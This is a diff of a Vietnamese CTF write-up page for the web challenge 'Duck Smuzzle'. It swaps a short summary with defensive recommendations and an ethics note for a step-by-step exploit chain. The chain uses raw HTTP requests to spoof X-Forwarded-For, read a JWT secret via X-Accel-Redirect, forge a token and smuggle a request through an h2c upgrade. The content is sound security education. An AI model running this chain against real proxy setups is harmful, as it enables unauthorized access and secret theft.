@@ -5,74 +5,131 @@
   <meta name="viewport" content="width=device-width,initial-scale=1">
   <meta name="theme-color" content="#090b0b">
   <title>Duck Smuzzle | Hoang Ngoc Lam</title>
-  <meta name="description" content="X-Forwarded-For bypass, OpenAPI leak, X-Accel-Redirect file read, JWT forgery và h2c smuggling trong một chuỗi khai thác.">
+  <meta name="description" content="Chuỗi multi-proxy được kiểm chứng: spoof XFF, lộ password qua OpenAPI, X-Accel-Redirect đọc JWT secret và h2c smuggling.">
   <link rel="stylesheet" href="../../../static/css/writeup.css">
 </head>
 <body>
   <div class="noise" aria-hidden="true"></div>
   <header class="article-header">
     <a class="brand" href="../../../">HL<span>//</span>SEC</a>
-    <a class="back-link" href="../../../#writeups">← Tất cả writeup</a>
+    <a class="back-link" href="../../../events/">← Danh mục cuộc thi</a>
   </header>
   <main>
     <section class="article-hero">
       <div class="article-kicker"><span>V1T CTF 2026</span><span>Web</span></div>
       <h1>Duck Smuzzle</h1>
-      <p class="article-summary">X-Forwarded-For bypass, OpenAPI leak, X-Accel-Redirect file read, JWT forgery và h2c smuggling trong một chuỗi khai thác.</p>
+      <p class="article-summary">Chuỗi multi-proxy được kiểm chứng: spoof XFF, lộ password qua OpenAPI, X-Accel-Redirect đọc JWT secret và h2c smuggling.</p>
       <div class="article-meta">
         <span>2026-06-28</span>
-        <span>8 phút</span>
         <span>Hard</span>
-        <span>Tài liệu nhóm</span>
       </div>
       <div class="skill-tags"><span>XFF bypass</span><span>OpenAPI</span><span>LFI</span><span>JWT</span><span>h2c</span></div>
     </section>
-    <div class="source-note"><strong>Ghi nhận tác giả gốc:</strong> tungdlm99. Đây là tài liệu nhóm được biên tập lại bằng tiếng Việt; hồ sơ không nhận quyền tác giả thay cho nguồn gốc.</div>
     <div class="article-layout">
-      <article class="writeup-body"><blockquote>
-<p><strong>Ghi nhận nguồn:</strong> bài gốc trong kho tư liệu mang tác giả <code>tungdlm99</code>. Bản tiếng Việt này là phần biên tập tóm lược cho kho kiến thức của đội.</p>
-</blockquote>
-<h2 id="pham-vi-va-muc-tieu">Phạm vi và mục tiêu</h2>
-<p>Mục tiêu là đi qua nhiều lớp proxy và service để truy cập route <code>/duck</code> bị chặn. Bài kiểm tra khả năng đọc trust boundary giữa client, reverse proxy, API và giao thức upstream.</p>
-<h2 id="tom-tat-chuoi-khai-thac">Tóm tắt chuỗi khai thác</h2>
-<pre><code class="language-text">X-Forwarded-For spoofing
-  → truy cập OpenAPI nội bộ
-  → operationId làm lộ handler password
-  → X-Accel-Redirect arbitrary file read
-  → lấy JWT secret và forge token
-  → h2c request smuggling
-  → truy cập /duck
+      <article class="writeup-body"><h2 id="tom-tat-exploit-chain">Tóm tắt exploit chain</h2>
+<pre><code class="language-text">nginx:81 + spoofed X-Forwarded-For
+  -&gt; FastAPI allowlist bypass
+  -&gt; /openapi.json lộ password trong operationId
+  -&gt; response header injection
+  -&gt; X-Accel-Redirect đọc /private/.jwtenv
+  -&gt; forge HS256 JWT role=duck
+  -&gt; h2c upgrade qua Caddy
+  -&gt; HTTP/2 stream tới /duck vượt rule chặn theo path
 </code></pre>
-<h2 id="phan-tich-ky-thuat">Phân tích kỹ thuật</h2>
-<p>Allowlist tin trực tiếp <code>X-Forwarded-For</code>, vì vậy client có thể tự nhận mình là nguồn nội bộ. OpenAPI schema sau lớp kiểm soát này không chỉ mô tả endpoint mà còn làm lộ thông tin triển khai qua <code>operationId</code>.</p>
-<p>Credential thu được kích hoạt một response có <code>X-Accel-Redirect</code>. Khi đường dẫn nội bộ không được chuẩn hóa, Nginx trở thành primitive đọc file và làm lộ secret ký JWT. Tuy vậy, JWT admin vẫn chưa đủ vì Caddy chặn route mục tiêu. Lớp cuối cùng khai thác sự khác biệt xử lý HTTP/1.1 và h2c giữa proxy với upstream để đưa request bị cấm tới backend.</p>
-<h2 id="tac-dong">Tác động</h2>
-<ul>
-<li>Bypass allowlist dựa trên header do client kiểm soát.</li>
-<li>Đọc file nội bộ và giả mạo danh tính.</li>
-<li>Vượt qua route policy tại reverse proxy.</li>
-</ul>
-<h2 id="khuyen-nghi-phong-thu">Khuyến nghị phòng thủ</h2>
-<ul>
-<li>Chỉ tin proxy header từ reverse proxy đã định danh.</li>
-<li>Không đưa secret hoặc tên handler nhạy cảm vào schema công khai.</li>
-<li>Dùng mapping file ID phía server thay vì nhận đường dẫn.</li>
-<li>Tắt h2c upgrade không cần thiết và đồng nhất parsing giữa các lớp proxy.</li>
-</ul>
-<h2 id="bai-hoc">Bài học</h2>
-<p>Không đánh giá từng lỗi riêng lẻ. Một lỗi “chỉ lộ schema” có thể cung cấp dữ liệu cần cho lớp tiếp theo và trở thành mắt xích quyết định.</p>
+<h2 id="kien-truc-va-trust-boundary">Kiến trúc và trust boundary</h2>
+<p>Ba hop xử lý client IP khác nhau:</p>
+<table>
+<thead>
+<tr>
+<th>Thành phần</th>
+<th>Hành vi liên quan</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Caddy :80</td>
+<td>chặn <code>/duck*</code>, ghi đè <code>X-Forwarded-For</code>, bật h2c</td>
+</tr>
+<tr>
+<td>nginx :81</td>
+<td>chặn <code>/duck</code>, prepend client IP vào XFF, có location <code>/private</code> internal</td>
+</tr>
+<tr>
+<td>FastAPI</td>
+<td><code>fastapi-guard</code> chỉ cho IP <code>67.67.67.67</code>; tin entry đầu của XFF</td>
+</tr>
+</tbody></table>
+<p>Vì Caddy ghi đè XFF, request phải đi thẳng nginx port 81. Nginx prepend IP thật ở cuối, nên header gửi bởi client vẫn là entry đầu mà FastAPI tin.</p>
+<h2 id="1-bypass-allowlist-va-xac-minh">1. Bypass allowlist và xác minh</h2>
+<pre><code class="language-http">GET /openapi.json HTTP/1.1
+Host: target:81
+X-Forwarded-For: 67.67.67.67
+Connection: close
+</code></pre>
+<p>Control test cho kết quả:</p>
+<pre><code class="language-text">Không có X-Forwarded-For spoof  -&gt; 403
+X-Forwarded-For: 67.67.67.67    -&gt; 200
+</code></pre>
+<p>Đây xác nhận đúng hop và đúng cách FastAPI lấy client IP trước khi chuyển sang bước tiếp theo.</p>
+<h2 id="2-password-nam-trong-openapi-operationid">2. Password nằm trong OpenAPI operationId</h2>
+<p>FastAPI tự sinh <code>operationId</code> từ tên function handler. Challenge đổi tên handler <code>/duck</code> thành một token ngẫu nhiên; schema public vô tình xuất token đó:</p>
+<pre><code class="language-json">{
+  &quot;paths&quot;: {
+    &quot;/duck&quot;: {
+      &quot;get&quot;: {
+        &quot;operationId&quot;: &quot;d8XAO6H7enCGx5V4fWhsBvgztyPNEbKq&quot;
+      }
+    }
+  }
+}
+</code></pre>
+<p>Giá trị này là tham số <code>password</code> được <code>/flag</code> và <code>/duck</code> kiểm tra.</p>
+<h2 id="3-x-accel-redirect-thanh-file-read">3. X-Accel-Redirect thành file read</h2>
+<p>Route <code>/flag</code> nằm trong exclude path của guard và cho phép set response header. Với password ở trên, đặt header <code>X-Accel-Redirect</code> làm nginx nội bộ phục vụ location <code>/private</code>.</p>
+<pre><code class="language-http">GET /flag?password=d8XAO6H7enCGx5V4fWhsBvgztyPNEbKq&amp;response.headers[X-Accel-Redirect]=/private HTTP/1.1
+Host: target:81
+X-Forwarded-For: 67.67.67.67
+</code></pre>
+<p><code>/private</code> không thể gọi trực tiếp từ client vì nginx đánh dấu <code>internal</code>, nhưng header do upstream phát ra được nginx tin. Response trả file <code>.jwtenv</code>:</p>
+<pre><code class="language-text">JWT_SECRET=&lt;signing-secret&gt;
+</code></pre>
+<h2 id="4-forge-jwt-dung-claim">4. Forge JWT đúng claim</h2>
+<p>Token không cần nhiều payload; backend chỉ kiểm tra claim role:</p>
+<pre><code class="language-json">{&quot;role&quot;:&quot;duck&quot;}
+</code></pre>
+<p>Ký header/payload bằng <code>HS256</code> và <code>JWT_SECRET</code> vừa đọc. Khi thử token ký bằng password từ schema hoặc chuỗi dev, backend trả <code>quack</code>; chỉ secret từ <code>.jwtenv</code> mới qua authorization.</p>
+<h2 id="5-h2c-upgrade-de-di-qua-path-filter">5. h2c upgrade để đi qua path filter</h2>
+<p>Request HTTP/1.1 trực tiếp tới <code>/duck</code> bị Caddy và nginx chặn. Caddy lại chấp nhận upgrade h2c:</p>
+<pre><code class="language-http">GET / HTTP/1.1
+Host: target
+Connection: Upgrade, HTTP2-Settings
+Upgrade: h2c
+HTTP2-Settings: AAMAAABkAARAAAAAAAIAAAAA
+</code></pre>
+<p>Sau <code>101 Switching Protocols</code>, socket chuyển sang HTTP/2 cleartext. Stream HTTP/2 gửi phía trong mang toàn bộ dữ liệu cần thiết:</p>
+<pre><code class="language-text">:method: GET
+:path: /duck?password=d8XAO6H7enCGx5V4fWhsBvgztyPNEbKq
+x-forwarded-for: 67.67.67.67
+cookie: role=&lt;JWT HS256 forged&gt;
+</code></pre>
+<p>Path matcher ở lớp HTTP/1.1 của Caddy không còn nhìn thấy request <code>/duck</code> bên trong tunnel. Đồng thời XFF trong stream không bị Caddy ghi đè, nên FastAPI vẫn coi request là từ IP allowlist.</p>
+<h2 id="dau-vet-kiem-chung">Dấu vết kiểm chứng</h2>
+<pre><code class="language-text">[+] /openapi.json qua nginx + spoofed XFF: 200
+[+] operationId lấy được password handler
+[+] /private trả JWT_SECRET qua X-Accel-Redirect
+[+] Caddy trả 101 Switching Protocols
+[FLAG] v1t{wh0_smuggl3_my_403}
+</code></pre>
+<h2 id="flag">Flag</h2>
+<pre><code class="language-text">v1t{wh0_smuggl3_my_403}
+</code></pre>
 </article>
       <nav class="article-toc" aria-label="Mục lục">
     <p class="toc-eyebrow">Mục lục bài viết</p>
     <ol>
-      <li class="toc-level-2"><a href="#pham-vi-va-muc-tieu">Phạm vi và mục tiêu</a></li><li class="toc-level-2"><a href="#tom-tat-chuoi-khai-thac">Tóm tắt chuỗi khai thác</a></li><li class="toc-level-2"><a href="#phan-tich-ky-thuat">Phân tích kỹ thuật</a></li><li class="toc-level-2"><a href="#tac-dong">Tác động</a></li><li class="toc-level-2"><a href="#khuyen-nghi-phong-thu">Khuyến nghị phòng thủ</a></li><li class="toc-level-2"><a href="#bai-hoc">Bài học</a></li>
+      <li class="toc-level-2"><a href="#tom-tat-exploit-chain">Tóm tắt exploit chain</a></li><li class="toc-level-2"><a href="#kien-truc-va-trust-boundary">Kiến trúc và trust boundary</a></li><li class="toc-level-2"><a href="#1-bypass-allowlist-va-xac-minh">1. Bypass allowlist và xác minh</a></li><li class="toc-level-2"><a href="#2-password-nam-trong-openapi-operationid">2. Password nằm trong OpenAPI operationId</a></li><li class="toc-level-2"><a href="#3-x-accel-redirect-thanh-file-read">3. X-Accel-Redirect thành file read</a></li><li class="toc-level-2"><a href="#4-forge-jwt-dung-claim">4. Forge JWT đúng claim</a></li><li class="toc-level-2"><a href="#5-h2c-upgrade-de-di-qua-path-filter">5. h2c upgrade để đi qua path filter</a></li><li class="toc-level-2"><a href="#dau-vet-kiem-chung">Dấu vết kiểm chứng</a></li><li class="toc-level-2"><a href="#flag">Flag</a></li>
     </ol>
   </nav>
     </div>
-    <aside class="scope-note">
-      <strong>Phạm vi đạo đức.</strong>
-      Nội dung mô tả kỹ thuật trong môi trường CTF/lab được cấp quyền. Không áp dụng lên hệ thống thực khi chưa có sự cho phép rõ ràng.
-    </aside>
   </main>
   <footer>
     <p>Hoang Ngoc Lam · Web Application Security · Offensive Security</p>
